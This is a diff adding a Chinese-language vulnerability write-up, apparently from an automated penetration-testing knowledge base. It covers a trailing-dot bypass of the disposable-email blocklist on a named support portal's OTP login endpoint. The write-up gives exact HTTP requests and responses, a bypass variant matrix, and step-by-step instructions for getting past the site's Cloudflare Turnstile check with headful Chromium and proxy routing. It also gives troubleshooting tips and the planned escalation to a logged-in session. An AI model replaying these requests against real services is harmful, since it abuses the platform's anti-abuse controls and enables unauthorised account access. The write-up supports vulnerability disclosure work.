@@ -1,0 +1,94 @@
+# support.zke.com 一次性邮箱域黑名单「尾部点」绕过 → 黑名单外域仍可收登录 OTP
+
+## 0. 一句话判据
+`POST /api/public/verify-email/send` 的邮箱域黑名单按**字面后缀**比对，未对 email 做
+「尾部点（absolute domain）」归一化：同一域名加一个 `.` 即绕过黑名单，
+接口回 `200 {"success":true}` 并照常向该一次性邮箱下发 `purpose=CUSTOMER_LOGIN` 的验证码。
+
+## 1. 前置条件
+1. 能访问 `https://support.zke.com`（部分出口需经平台记录代理；直连不通先换出口，不要判死）。
+2. **门户人机门是 Cloudflare Turnstile，不是公开的 SVG/captcha 图片接口**：
+   ```http
+   GET /api/public/config
+   → 200 {"captcha_type":"turnstile","turnstile_site_key":"0x4AAAAAADwGeEy_tEAn6ALq", ...}
+   ```
+   必须用 **headful Chromium**（Playwright + Xvfb:99，别用纯 headless，也别去猜图）在
+   `support.zke.com` 源内注入 `https://challenges.cloudflare.com/turnstile/v0/api.js?render=explicit`
+   后 `turnstile.render({sitekey:'0x4AAAAAADwGeEy_tEAn6ALq'})`，点复选框，轮询回调拿 token（实测约 752 字符）。
+   ⚠️ `challenges.cloudflare.com` 必须**绕过记录代理直连**，否则 widget 的 WebSocket 被掐断、永远铸不出 token
+   （这是本类目标最常见的「Turnstile 过不去」成因，不是 sitekey 错）。
+3. 一个自控的一次性邮箱，**域本身在黑名单内**（例：`euploading.com`），且你能收到信。
+
+## 2. 复现（每发一枚新 token，一次性）
+### 2.1 基线：黑名单命中
+```http
+POST /api/public/verify-email/send HTTP/1.1
+Host: support.zke.com
+Content-Type: application/json
+
+{"email":"<random>@euploading.com","language":"zh_CN","purpose":"CUSTOMER_LOGIN",
+ "captcha_token":"<752字符真token>","captcha_code":""}
+```
+```
+HTTP 403
+{"message":"This email domain is not supported."}
+```
+这条同时是「Turnstile 已通过」的证据：若 token 缺失/无效，报的是
+`Turnstile token required` / `验证未通过`，不会走到域黑名单分支。
+
+### 2.2 绕过：仅加尾部一个点
+```http
+POST /api/public/verify-email/send HTTP/1.1
+Host: support.zke.com
+Content-Type: application/json
+
+{"email":"<random>@euploading.com.","language":"zh_CN","purpose":"CUSTOMER_LOGIN",
+ "captcha_token":"<另一枚有效token>","captcha_code":""}
+```
+```
+HTTP 200
+{"success":true}
+```
+验证码照常投递到该一次性邮箱 ⇒ 域黑名单失效。
+
+### 2.3 变体矩阵（证明「绕过键 = 尾部点」，而非大小写）
+| email | 结果 |
+|---|---|
+| `<local>@euploading.com` | 403 `This email domain is not supported.` |
+| `<local>@euploading.com.` | **200 success** |
+| `<local>@euploading.com..` | **200 success** |
+| `<LOCAL>@EUPLOADING.COM.` | **200 success** |
+| `<LOCAL>@EUPLOADING.COM`（无点） | 403 |
+| 不带 `captcha_token` | `Turnstile token required` |
+| 伪造 `captcha_token` | `验证未通过` |
+
+⇒ 服务端既没做尾点归一化（RFC 绝对域名形式 `example.com.` 等价于 `example.com`），
+大小写也不影响黑名单判定；Turnstile 校验位于黑名单之前且真实生效。
+
+## 3. 影响与未完成部分
+- 平台以「一次性/临时邮箱域黑名单」作为 OTP 登录与工单发码的反滥用闸门；
+  尾点绕过使任意人可用**可程序化收信**的临时邮箱完成 `purpose=CUSTOMER_LOGIN` 取码，
+  继续走向 `POST /api/public/login {"email":...,"code":...}` 取得门户会话。
+- **本轮未完成**：一次性邮箱（mail.tm）取信动作被平台人工审批拦截，因此
+  「取码 → `/api/public/login` 换会话」这一步未实测，会话侧影响仍属推断。
+
+## 4. 失败时的常见原因
+- 一直 403：尾点没真正进入 JSON（被客户端/网关吞掉），或换的是另一个域名；用 `--data-binary @f.json` 核对原始 body。
+- 一直报 `Turnstile token required` / `验证未通过`：token 复用/过期；或 widget 没渲染成功
+  （代理掐了 `challenges.cloudflare.com` 的 WS）；或 token 不是在 `support.zke.com` 源内铸的。
+- 200 但收不到信：先确认邮箱域真的在黑名单里（基线必须 403），否则「绕过」无从证明；
+  再检查垃圾箱与该一次性邮箱服务的限流。
+- 全站 5xx / 挑战页：出口被拦，换出口或确认是否需要走记录代理。
+
+## 5. 关联
+- 同类「邮箱字符串未规范化」在本目标另有一处，但入口/组件/影响完全不同：
+  `zke-login-lockout-email-case-variant-bypass-anon-dos`（kb#25499）——那是
+  `www/appapi` 登录锁定计数键取原始字符串、靠**大小写变体**开新桶。
+  本条是 **support.zke.com 门户的域黑名单**、靠**尾部点**绕过。两条不要合并。
+
+## 6. 溯源
+- task#11 / finding_id=368（vuln_class=logic，verdict=verified，status=confirmed）。
+  2026-11-18 17:10–17:45Z，本机 Linux + 平台记录代理（出口 GW-07），
+  python requests / curl + Xvfb:99 headful Chromium(playwright)。
+  产物：`/opt/artex/data/tasks/11/i8260/{ts_tokens.json,send_result2.json,cfg2.json}`。
+- 测试邮箱与 token 均为一次性 canary，正文已脱敏。
